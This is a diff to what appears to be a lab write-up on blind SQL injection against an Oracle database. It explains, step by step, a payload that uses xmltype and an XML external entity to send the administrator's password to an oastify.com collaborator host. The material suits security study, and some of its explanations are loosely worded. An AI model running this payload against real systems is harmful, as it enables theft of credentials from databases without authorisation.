@@ -146,6 +146,16 @@ now it's time for editing the query to get the password of administrator user. q
  
 2) UNION to combines the results of two or more SELECT statements into a single table of all the rows from each SELECT statement.SELECT to retrieve data from one or more tables within an SQL database. It allows you to specify which columns to retrieve, which table or tables to retrieve from, and optional WHERE conditions to filter the results.
 
-3) EXTRACTVALUE
-  
+3) EXTRACTVALUE this is an XML function that returns data from an XML document. note that there are difference between their EXTRACTVALUE and entity. The main difference between EXTRACTVALUE and entity references is that EXTRACTVALUE is an SQL/XML function used to extract data from an XML document, whereas entity references are used in XML to represent specific characters or symbols.
 
+4) xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.39at9e2to3g09g5xrjqlc6furlxhld92.oastify.com/">+%25remote%3b]>') is an XML document that is being created on the fly. The document contains an external entity reference %remote; which points to a URL that contains the encoded password of the database's administrator. This entity reference is expanded by EXTRACTVALUE() to retrieve the actual password.
+
+5) FROM+dual is type of syntax of oracle database the original SQL query with the malicious code.
+
+
+6) -- indicates the start of a comment that causes the rest of the original query to be ignored.
+
+
+****
+
+now send the request and see what happend :
